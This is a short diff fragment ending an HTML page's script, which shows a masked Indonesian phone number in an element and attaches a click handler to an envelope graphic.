+            const phoneEl = document.getElementById('targetPhone');
+            if (phoneEl && userData.phone) {
+                const maskedPhone = userData.phone.slice(0, 3) + " **** " + userData.phone.slice(-4);
+                phoneEl.innerHTML = `+62 ${maskedPhone}`;
+            }
+        }
+
+        // Attach event ke amplop
+        const envelope = document.getElementById('envelopeContainer');
+        envelope.addEventListener('click', onEnvelopeClick);
+    </script>
+</body>
+</html>
